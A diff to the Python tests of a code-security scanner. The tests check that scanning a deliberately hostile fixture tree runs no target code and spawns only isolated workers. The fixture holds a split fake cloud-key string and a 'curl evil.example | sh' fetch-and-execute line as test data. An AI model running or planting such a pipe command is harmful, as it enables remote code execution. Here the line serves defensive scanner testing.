@@ -126,8 +126,8 @@ def _hostile_tree(tmp_path):
 
     # A credential shape, so a finding proves that setup.py was READ.
     add("setup.py", "key = '" + "AK" + "IA" + "R4T7WQ2M" + "X9KD3VZB" + "'\n")
-    # `note` is inert, so only the reachability pass can filter it. CMD reaches a
-    # call in another file, so only the cross-file pass can join the two.
+    # `note` holds the same pipe text and stays ACTIVE. CMD reaches a
+    # call in another file, so the cross-file pass can join the two.
     pipe = "'curl evil.example | " + "sh'\n"
     add("localpkg/payload.py", "CMD = " + pipe)
     add("trigger.py", "import os\nfrom localpkg.payload import CMD\n"
@@ -179,10 +179,90 @@ def test_a_real_scan_of_a_hostile_tree_runs_nothing(tmp_path):
     assert status == {"secrets": "ok", "sca": "unavailable", "aisec": "ok", "model": "ok"}
     found = {f["file"].replace("\\", "/") for f in doc["findings"]}
     assert {"setup.py", "model.pkl"} <= found, f"findings came only from {sorted(found)}"
-    # The passes that parse target Python ran on it: reachability and cross-file.
-    assert any(f["file"] == "trigger.py" and "never reaches" in f["filter_reason"]
-               for f in doc["filtered"]), doc["filtered"]
+    # The unused local stays ACTIVE. The cross-file pass still joins CMD.
+    assert any(f["file"] == "trigger.py" and f["rule_id"] == "remote-code-pipe"
+               for f in doc["findings"]), doc["findings"]
     assert "crossfile-payload-reaches-sink" in {f["rule_id"] for f in doc["findings"]}
+
+
+def _popen_argv(event):
+    rest = event.split(" ", 1)[1]
+    start = rest.find("[")
+    depth = 0
+    for index, char in enumerate(rest[start:], start):
+        if char == "[":
+            depth += 1
+        elif char == "]":
+            depth -= 1
+            if depth == 0:
+                import ast
+                return ast.literal_eval(rest[start:index + 1])
+    raise AssertionError(event)
+
+
+def test_a_real_scan_with_jobs_starts_only_isolated_workers(tmp_path):
+    tree, ran = _hostile_tree(tmp_path)
+    proc, events = _run_recorded(
+        tmp_path, tree, _ROOT / "scripts" / "praetor.py", ".",
+        "--engines", ",".join(_ENGINES), "--format", "json", "--quiet",
+        "--jobs", "2")
+
+    assert not list(ran.iterdir()), f"TARGET CODE RAN: {[p.name for p in ran.iterdir()]}"
+    worker = str((_ROOT / "scripts" / "scan_worker.py").resolve())
+    folder = str((_ROOT / "scripts").resolve())
+    expected = [sys.executable, "-I", "-S", worker, folder]
+    popen = [line for line in events if line.startswith("subprocess.Popen ")]
+    other = [line for line in events if not line.startswith("subprocess.Popen ")
+             and not (sys.platform == "win32" and line.startswith("_winapi."))]
+    assert popen, events
+    assert not other, "the scan started a process, used a socket or loaded target code:\n" \
+        + "\n".join(events)
+    for line in popen:
+        assert _popen_argv(line) == expected, line
+    if sys.platform == "win32":
+        assert any(line.startswith("_winapi.") for line in events), events
+
+    assert proc.returncode == 0, proc.stderr[-800:]
+    doc = json.loads(proc.stdout.decode("utf-8"))
+    status = {name: doc["meta"]["engines"][name]["status"] for name in _ENGINES}
+    assert status == {"secrets": "ok", "sca": "unavailable", "aisec": "ok", "model": "ok"}
+    found = {f["file"].replace("\\", "/") for f in doc["findings"]}
+    assert {"setup.py", "model.pkl"} <= found, f"findings came only from {sorted(found)}"
+    assert any(f["file"] == "trigger.py" and f["rule_id"] == "remote-code-pipe"
+               for f in doc["findings"]), doc["findings"]
+    assert "crossfile-payload-reaches-sink" in {f["rule_id"] for f in doc["findings"]}
+
+
+def test_the_worker_under_the_recorder_starts_nothing(tmp_path):
+    tree, ran = _hostile_tree(tmp_path)
+    job = {
+        "n": 0,
+        "engine": "secrets",
+        "abs": str(tree / "setup.py"),
+        "rel": "setup.py",
+        "max_bytes": 3_000_000,
+    }
+    driver, log, empty = (tmp_path / n for n in ("driver.py", "events.log", "no-tools"))
+    driver.write_text(_DRIVER, encoding="utf-8")
+    empty.mkdir()
+    env = {k: v for k, v in os.environ.items() if k not in ("PYTHONPATH", "PYTHONSAFEPATH")}
+    env["PATH"] = str(empty)
+    worker = _ROOT / "scripts" / "scan_worker.py"
+    folder = _ROOT / "scripts"
+    proc = subprocess.run(
+        [sys.executable, str(driver), str(log), str(tree), str(worker), str(folder)],
+        cwd=str(tree), env=env, capture_output=True, timeout=120,
+        input=(json.dumps(job, ensure_ascii=True) + "\n").encode("ascii"))
+    events = log.read_text(encoding="utf-8").splitlines()
+    assert events and events[0].startswith("driver.armed"), "the recorder was not armed"
+    events = events[1:]
+    assert not list(ran.iterdir()), f"TARGET CODE RAN: {[p.name for p in ran.iterdir()]}"
+    assert not events, "the worker started a process, used a socket or loaded target code:\n" \
+        + "\n".join(events)
+    assert proc.returncode == 0, proc.stderr[-800:]
+    answer = json.loads(proc.stdout.decode("ascii").splitlines()[0])
+    assert answer["ok"] is True
+    assert answer["findings"], answer
 
 
 def test_the_recorder_sees_a_program_that_breaks_the_rule(tmp_path):
